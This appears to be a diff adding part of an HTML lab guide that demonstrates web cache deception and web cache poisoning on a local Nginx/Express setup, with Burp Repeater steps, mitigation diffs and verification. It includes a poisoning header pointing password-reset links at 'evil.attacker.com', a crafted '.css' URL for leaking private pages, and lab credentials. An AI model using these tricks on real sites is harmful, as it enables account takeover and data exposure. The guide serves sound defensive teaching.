+    <li><div class="box"></div><div><strong>WCP-1 — Poison (BYPASS):</strong> Repeater "WCP – Poison" tab. Request with <code>X-Forwarded-Host: evil.attacker.com</code>. Response: <code>BYPASS</code>, <code>evil.attacker.com</code> visible in body.</div></li>
+    <li><div class="box"></div><div><strong>WCP-2 — Victim (HIT) ★ key proof:</strong> Repeater "WCP – Victim" tab. Request: no special headers. Response: <code>X-Cache-Status: HIT</code>, <code>X-Cached-At</code> older than <code>Date</code>, same poisoned link in body.</div></li>
+    <li><div class="box"></div><div><strong>Config evidence:</strong> Open <code>nginx.conf</code> and highlight the <code>proxy_ignore_headers Cache-Control</code> directive (WCD root cause) and the <code>proxy_cache_key "$scheme$proxy_host$uri"</code> directive (WCP root cause — excludes X-Forwarded-Host).</div></li>
+  </ul>
+</div>
+
+<!-- ─────────────────────────────────────────────────────────────────────────────
+     SECTION — MITIGATION & VERIFICATION
+═════════════════════════════════════════════════════════════════════════════ -->
+<div class="section">
+  <div class="section-title"><span class="tag t-fix">Stage 4</span> Mitigation &amp; Verification</div>
+
+  <p style="font-size:0.85rem;color:var(--dim);margin-bottom:1.1rem">
+    Apply one or both fixes to <code>nginx/nginx.conf</code>, rebuild, then use Burp Repeater to confirm each attack is blocked.
+    The pre-built fixed config is at <code>nginx/nginx-fixed.conf</code> — copy it over <code>nginx.conf</code> to apply all four fixes at once.
+  </p>
+
+  <!-- How to apply -->
+  <div class="step">
+    <div class="step-hdr"><div class="snum s-setup">0</div><div class="step-title">Apply the fixes and rebuild</div></div>
+    <div class="step-body">
+      <p><strong>Option A — apply all fixes at once (recommended for demo):</strong></p>
+      <div class="http-block">
+        <div class="cmt"># PowerShell (from project root)</div>
+        <div class="rl">Copy-Item nginx\nginx-fixed.conf nginx\nginx.conf</div>
+        <div class="rl">docker compose up --build -d</div>
+      </div>
+      <p style="margin-top:0.5rem"><strong>Option B — apply individual edits to nginx/nginx.conf:</strong> see the diff blocks below, then run <code>docker compose up --build -d</code>.</p>
+      <div class="callout ci" style="margin-top:0.65rem">
+        <span class="callout-icon">ℹ</span>
+        <div>After rebuilding, the Nginx cache still contains any entries from the attack demo. That is fine — new requests use the updated rules. You can also purge the cache: <code>docker exec &lt;nginx-container&gt; rm -rf /var/cache/nginx/*</code> then <code>docker compose restart nginx</code>.</div>
+      </div>
+    </div>
+  </div>
+
+  <!-- ======= WCD MITIGATION ======= -->
+  <div style="margin:1.5rem 0 0.5rem;font-size:0.95rem;font-weight:700;color:#fff;border-left:3px solid var(--victim);padding-left:0.6rem">Web Cache Deception — Fixes</div>
+
+  <div class="step">
+    <div class="step-hdr"><div class="snum s-setup">1</div><div class="step-title">Fix 1 (Nginx) — Respect <code>Cache-Control: private, no-store</code></div></div>
+    <div class="step-body">
+      <p>In <code>nginx/nginx.conf</code>, inside the <code>location ~* \.(css|js|…)$</code> block, <strong>remove</strong> the <code>proxy_ignore_headers</code> line. Nginx will then obey the backend’s <code>Cache-Control: private, no-store</code> and refuse to cache <code>/dashboard/*.css</code>.</p>
+      <div class="http-block">
+        <span class="diff-ctx">    proxy_cache_valid  200 10m;</span>
+        <span class="diff-rm">    proxy_ignore_headers Cache-Control Expires Set-Cookie;  ← REMOVE this line</span>
+        <span class="diff-ctx">    proxy_cache_key    &quot;$scheme$proxy_host$uri&quot;;</span>
+      </div>
+    </div>
+  </div>
+
+  <div class="step">
+    <div class="step-hdr"><div class="snum s-setup">2</div><div class="step-title">Fix 2 (Nginx) — Defense-in-depth: never cache authenticated requests</div></div>
+    <div class="step-body">
+      <p>Add <code>proxy_no_cache</code> and <code>proxy_cache_bypass</code> keyed on the presence of any session cookie. This prevents authenticated responses from being stored or served from cache, regardless of extension or Cache-Control.</p>
+      <div class="http-block">
+        <span class="diff-ctx">    proxy_cache_valid  200 10m;</span>
+        <span class="diff-add">    proxy_no_cache     $http_cookie;   ← ADD: never store responses with a cookie</span>
+        <span class="diff-add">    proxy_cache_bypass $http_cookie;   ← ADD: never serve cached to cookie holders</span>
+        <span class="diff-ctx">    proxy_cache_key    &quot;$scheme$proxy_host$uri&quot;;</span>
+      </div>
+    </div>
+  </div>
+
+  <div class="step">
+    <div class="step-hdr"><div class="snum s-setup">3</div><div class="step-title">Fix 3 (Backend) — Remove path-info leniency from Express route</div></div>
+    <div class="step-body">
+      <p>In <code>backend/server.js</code>, change the wildcard route to an exact match. This eliminates the application-layer root cause: <code>/dashboard/report.css</code> will return 404 instead of the private page.</p>
+      <div class="http-block">
+        <span class="diff-rm">app.get('/dashboard*',  (req, res) =&gt; { …  ← CHANGE: wildcard matches all subpaths</span>
+        <span class="diff-add">app.get('/dashboard',  (req, res) =&gt; { …  ← exact match only</span>
+        <span class="diff-add">app.get('/dashboard/*', (req, res) =&gt; res.status(404).send('Not found')); ← ADD</span>
+      </div>
+    </div>
+  </div>
+
+  <!-- WCD Verify -->
+  <div class="step">
+    <div class="step-hdr"><div class="snum" style="background:rgba(72,187,120,.2);color:var(--success);border:1px solid var(--success)">V</div><div class="step-title" style="color:var(--success)">Verify WCD fix in Burp Repeater</div></div>
+    <div class="step-body">
+      <p>After rebuilding, re-run the WCD attack steps:</p>
+      <div class="blabel">Step 1 — Victim request (with cookie), URL = /dashboard/account-report.css</div>
+      <div class="http-block">
+        <div class="ok">HTTP/1.1 200 OK</div>
+        <div><span class="miss hn">X-Cache-Status</span>: <span class="miss hv">BYPASS</span></div>
+        <div class="cmt">  ↑ “BYPASS” = Nginx bypassed cache because <code>$http_cookie</code> is set (Fix 2).</div>
+        <div class="cmt">  ↑ Response NOT stored in cache (proxy_no_cache $http_cookie).</div>
+      </div>
+      <div class="blabel">Step 2 — Attacker request (no cookie), same URL</div>
+      <div class="http-block">
+        <div class="ok">HTTP/1.1 302 Found  <span class="cmt">(or 200 with login form)</span></div>
+        <div><span class="miss hn">X-Cache-Status</span>: <span class="miss hv">MISS</span></div>
+        <div><span class="hn">Location</span>: <span class="hv">/   ← redirected to login — no private data</span></div>
+        <div class="cmt">  ↑ Cache is empty (nothing was stored from step 1). Nginx proxies to Express.</div>
+        <div class="cmt">  ↑ Express sees no session cookie → redirects to login. Attack failed.</div>
+      </div>
+      <div class="callout cs">
+        <span class="callout-icon">✔</span>
+        <div><strong>Fix confirmed</strong> if the attacker request returns a redirect to <code>/</code> or the login HTML, not ruchi’s account data. Screenshot both tabs side-by-side showing <code>BYPASS</code> (victim) and <code>302 / login form</code> (attacker).</div>
+      </div>
+    </div>
+  </div>
+
+  <!-- ======= WCP MITIGATION ======= -->
+  <div style="margin:1.5rem 0 0.5rem;font-size:0.95rem;font-weight:700;color:#fff;border-left:3px solid var(--attacker);padding-left:0.6rem">Web Cache Poisoning — Fixes</div>
+
+  <div class="step">
+    <div class="step-hdr"><div class="snum s-setup">4</div><div class="step-title">Fix 4 (Nginx) — Strip X-Forwarded-Host before forwarding to backend</div></div>
+    <div class="step-body">
+      <p>In <code>nginx/nginx.conf</code>, inside the <code>location = /support</code> block, <strong>replace</strong> the X-Forwarded-Host pass-through with an empty value. The backend will never receive the attacker’s forged host, so it always reflects the legitimate hostname.</p>
+      <div class="http-block">
+        <span class="diff-rm">    proxy_set_header   X-Forwarded-Host $http_x_forwarded_host;  ← REMOVE</span>
+        <span class="diff-add">    proxy_set_header   X-Forwarded-Host &quot;&quot;;  ← ADD (strip — backend sees empty value)</span>
+      </div>
+    </div>
+  </div>
+
+  <div class="step">
+    <div class="step-hdr"><div class="snum s-setup">5</div><div class="step-title">Fix 5 (Nginx) — Include X-Forwarded-Host in the cache key</div></div>
+    <div class="step-body">
+      <p>Belt-and-suspenders: even if the header leaked through, each distinct <code>X-Forwarded-Host</code> value now maps to its own cache slot. Normal visitors (who don’t send the header) use a different key and never receive a poisoned entry.</p>
+      <div class="http-block">
+        <span class="diff-rm">    proxy_cache_key    &quot;$scheme$proxy_host$uri&quot;;  ← CHANGE</span>
+        <span class="diff-add">    proxy_cache_key    &quot;$scheme$proxy_host$uri:$http_x_forwarded_host&quot;;  ← header added to key</span>
+      </div>
+    </div>
+  </div>
+
+  <div class="step">
+    <div class="step-hdr"><div class="snum s-setup">6</div><div class="step-title">Fix 6 (Backend) — Validate X-Forwarded-Host against an allowlist</div></div>
+    <div class="step-body">
+      <p>In <code>backend/server.js</code>, only reflect <code>X-Forwarded-Host</code> if it is in an allowlist of known legitimate hosts. All other values fall back to the real <code>Host</code> header.</p>
+      <div class="http-block">
+        <span class="diff-rm">    const host = req.get('X-Forwarded-Host') || req.get('host');  ← REPLACE</span>
+        <span class="diff-add">    const fwd  = req.get('X-Forwarded-Host');</span>
+        <span class="diff-add">    const ok   = ['localhost:8080', 'localhost'];</span>
+        <span class="diff-add">    const host = ok.includes(fwd) ? fwd : req.get('host');  ← allowlist check</span>
+      </div>
+    </div>
+  </div>
+
+  <!-- WCP Verify -->
+  <div class="step">
+    <div class="step-hdr"><div class="snum" style="background:rgba(72,187,120,.2);color:var(--success);border:1px solid var(--success)">V</div><div class="step-title" style="color:var(--success)">Verify WCP fix in Burp Repeater</div></div>
+    <div class="step-body">
+      <p>After rebuilding, re-run the WCP attack steps:</p>
+      <div class="blabel">Step 1 — Attacker poison request (X-Forwarded-Host: evil.attacker.com, Pragma: no-cache)</div>
+      <div class="http-block">
+        <div class="ok">HTTP/1.1 200 OK</div>
+        <div><span class="miss hn">X-Cache-Status</span>: <span class="miss hv">BYPASS</span></div>
+        <div class="bl">…&lt;a href="http://<span style="color:var(--success);">localhost:8080</span>/reset-password"&gt;…</div>
+        <div class="cmt">  ↑ Backend received empty X-Forwarded-Host (Fix 4) → reflected <code>localhost:8080</code>, not evil.attacker.com.</div>
+        <div class="cmt">  ↑ Even if this was cached, the key now includes X-Forwarded-Host (Fix 5) → different slot from victim requests.</div>
+      </div>
+      <div class="blabel">Step 2 — Victim request (no special headers)</div>
+      <div class="http-block">
+        <div class="ok">HTTP/1.1 200 OK</div>
+        <div><span class="miss hn">X-Cache-Status</span>: <span class="miss hv">MISS or HIT</span></div>
+        <div class="bl">…&lt;a href="http://<span style="color:var(--success);">localhost:8080</span>/reset-password"&gt;…</div>
+        <div class="cmt">  ↑ Victim gets the clean, legitimate link. <code>evil.attacker.com</code> does NOT appear.</div>
+      </div>
+      <div class="callout cs">
+        <span class="callout-icon">✔</span>
+        <div><strong>Fix confirmed</strong> if the victim response body does not contain <code>evil.attacker.com</code> and the password-reset link points to <code>localhost:8080</code>. Screenshot both tabs side-by-side.</div>
+      </div>
+    </div>
+  </div>
+
+</div>
+<!-- ═══════════════════════════════════════════════════════════════════════
+     SECTION 4 — QUICK REFERENCE
+════════════════════════════════════════════════════════════════════════ -->
+<div class="section">
+  <div class="section-title">Quick Reference</div>
+  <div class="ref">
+    <div class="ref-row"><span class="ref-key">Lab URL</span><span class="ref-val">http://localhost:8080</span></div>
+    <div class="ref-row"><span class="ref-key">Credentials</span><span class="ref-val">ruchi / password123</span></div>
+    <div class="ref-row"><span class="ref-key">Burp proxy port</span><span class="ref-val">8082 (changed from default 8080)</span></div>
+    <div class="ref-row"><span class="ref-key">Session cookie name</span><span class="ref-val">connect.sid</span></div>
+    <div class="ref-row"><span class="ref-key">WCD crafted URL</span><span class="ref-val rv-ok">/dashboard/account-report.css</span></div>
+    <div class="ref-row"><span class="ref-key">WCD evidence</span><span class="ref-val">X-Cache-Status: HIT + private data + no Cookie in request</span></div>
+    <div class="ref-row"><span class="ref-key">WCP target route</span><span class="ref-val rv-ok">/support</span></div>
+    <div class="ref-row"><span class="ref-key">WCP poison header</span><span class="ref-val rv-bad">X-Forwarded-Host: evil.attacker.com</span></div>
+    <div class="ref-row"><span class="ref-key">WCP bypass trick</span><span class="ref-val">Pragma: no-cache (triggers proxy_cache_bypass)</span></div>
+    <div class="ref-row"><span class="ref-key">Cache TTL</span><span class="ref-val">10 minutes (proxy_cache_valid 200 10m in nginx.conf)</span></div>
+    <div class="ref-row"><span class="ref-key">Cache age evidence</span><span class="ref-val">Compare <code>Date</code> (current, set by Nginx) vs <code>X-Cached-At</code> (frozen at generation time) — the difference is the cache age</span></div>
+    <div class="ref-row"><span class="ref-key">Vulnerable directive (WCD)</span><span class="ref-val rv-bad">proxy_ignore_headers Cache-Control Expires Set-Cookie</span></div>
+    <div class="ref-row"><span class="ref-key">Vulnerable directive (WCP)</span><span class="ref-val rv-bad">proxy_cache_key "$scheme$proxy_host$uri" (excludes X-Forwarded-Host)</span></div>
+  </div>
+</div>
+
+</div><!-- /content -->
+</body>
+</html>
